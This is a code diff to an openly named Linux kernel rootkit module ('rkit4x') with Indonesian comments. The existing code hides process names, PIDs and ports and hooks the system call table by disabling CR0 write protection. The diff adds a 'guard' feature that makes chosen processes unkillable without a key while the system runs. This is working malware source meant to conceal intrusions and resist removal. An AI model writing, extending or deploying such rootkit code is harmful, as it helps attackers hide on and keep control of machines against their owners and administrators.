@@ -27,14 +27,17 @@
 static char *hide;
 static char *hidepid;
 static char *hideport;              /* csv desimal */
+static char *guardcomm;             /* comm proses yang TIDAK BISA di-kill tanpa key */
 module_param(hide,     charp, 0000);
 module_param(hidepid,  charp, 0000);
 module_param(hideport, charp, 0000);
+module_param(guardcomm, charp, 0000);
 
 static char g_names[L4X_MAX_HIDE][L4X_NAME_LEN];
+static char g_guards[L4X_MAX_HIDE][L4X_NAME_LEN];
 static u32  g_pids[L4X_MAX_HIDE];
 static u16  g_ports[L4X_MAX_PORT];
-static int  g_nnames, g_npids, g_nports;
+static int  g_nnames, g_npids, g_nports, g_nguards;
 
 void l4x_list_init(const char *names_csv, const char *pids_csv,
 		   const char *ports_csv)
@@ -81,8 +84,46 @@ void l4x_list_init(const char *names_csv, const char *pids_csv,
 			kfree(buf);
 		}
 	}
-	pr_info("l4x: daftar hide = %d nama, %d pid, %d port\n",
-		g_nnames, g_npids, g_nports);
+	pr_info("l4x: daftar hide = %d nama, %d pid, %d port, %d guard\n",
+		g_nnames, g_npids, g_nports, g_nguards);
+}
+
+void l4x_guard_init(const char *comms_csv)
+{
+	char *buf, *tok, *save;
+
+	if (!comms_csv)
+		return;
+	buf = kstrdup(comms_csv, GFP_KERNEL);
+	if (!buf)
+		return;
+	for (tok = strsep(&buf, ","); tok && g_nguards < L4X_MAX_HIDE;
+	     tok = strsep(&buf, ",")) {
+		if (tok[0]) {
+			snprintf(g_guards[g_nguards], L4X_NAME_LEN, "%s", tok);
+			g_nguards++;
+		}
+	}
+	kfree(buf);
+}
+
+bool l4x_is_guarded_comm(const char *comm)
+{
+	int i;
+
+	if (!comm)
+		return false;
+	for (i = 0; i < g_nguards; i++)
+		if (strcmp(g_guards[i], comm) == 0)
+			return true;
+	return false;
+}
+
+/* true selama sistem normal berjalan — saat shutdown guard DIMATIKAN supaya
+ * systemd bisa menghentikan layanan (termasuk yang terjaga) tanpa hang */
+bool l4x_system_running(void)
+{
+	return system_state == SYSTEM_RUNNING;
 }
 
 bool l4x_is_hidden_name(const char *name)
@@ -138,6 +179,7 @@ static int __init rkit4x_init(void)
 
 	pr_info("l4x: memuat backend legacy (2.6 - 4.19)\n");
 	l4x_list_init(hide, hidepid, hideport);
+	l4x_guard_init(guardcomm);
 
 	ret = l4x_hooks_init();          /* sys_call_table + CR0.WP */
 	if (l4x_protect_init())
